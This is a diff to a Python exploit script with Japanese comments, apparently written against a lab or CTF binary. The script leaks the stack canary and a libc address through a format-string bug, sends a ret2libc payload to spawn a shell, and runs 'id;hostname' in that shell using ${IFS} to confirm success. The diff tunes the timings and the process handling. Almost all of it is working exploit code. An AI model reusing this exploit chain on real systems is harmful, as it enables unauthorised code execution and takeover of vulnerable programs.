@@ -43,7 +43,7 @@ def attempt(libc):
     """書式文字列で canary と libc 戻り先を漏らし ret2libc でシェル起動を試みる。"""
     master_fd, slave_fd = pty.openpty()
     set_tty_canonical(slave_fd)   # ^D を EOF として使う（raw だと read が 0 を返さない）
-    p = subprocess.Popen(argv(BIN), stdin=slave_fd, stdout=slave_fd, stderr=slave_fd, close_fds=True)
+    p = subprocess.Popen(argv(BIN), stdin=slave_fd, stdout=slave_fd, stderr=slave_fd, close_fds=True, start_new_session=True)
     # 親は slave を持たない。持ち続けると子が死んでも master に EOF/EIO が来ず、
     # read_for が自分のタイムアウトまで待ってしまう（実測: 子の死後 180 秒 blocked）。
     os.close(slave_fd)
@@ -51,8 +51,8 @@ def attempt(libc):
     try:
         # --- 1) 書式文字列でリーク（ループ中なので EOF 不要）---
         os.write(master_fd, b"%39$p.%41$p\n")
-        time.sleep(0.15)
-        line = read_for(master_fd).split(b"\n")[0]
+        time.sleep(0.08)
+        line = read_for(master_fd, 0.25).split(b"\n")[0]
         try:
             canary_s, libcret_s = line.split(b".")
             canary = int(canary_s, 16)
@@ -92,15 +92,15 @@ def attempt(libc):
             return None, "badchars(retry)"
 
         os.write(master_fd, payload + b"\n")   # トークン投入(scanf=1, printf は canary LSB=00 で停止)
-        time.sleep(0.15)
+        time.sleep(0.08)
         os.write(master_fd, b"\x04")           # Ctrl-D → ループ脱出 → main ret → ret2libc
-        time.sleep(0.3)
+        time.sleep(0.15)
 
         # --- 4) 対話シェルへコマンド送出（スペース可） ---
         # ${IFS} で送る（題材の echo では "MARKER${IFS}OK" のままなので偽陽性にならない）
         os.write(master_fd, f"id;hostname;echo${{IFS}}{stage_marker(5)}${{IFS}}OK\n".encode())
-        time.sleep(0.4)
-        out = read_for(master_fd, 0.6)
+        time.sleep(0.1)
+        out = read_for(master_fd, 0.6, stop_on=b" OK\n")
 
         if f"{stage_marker(5)} OK".encode() in out or b"uid=" in out:
             return (libc.address, canary, out), None
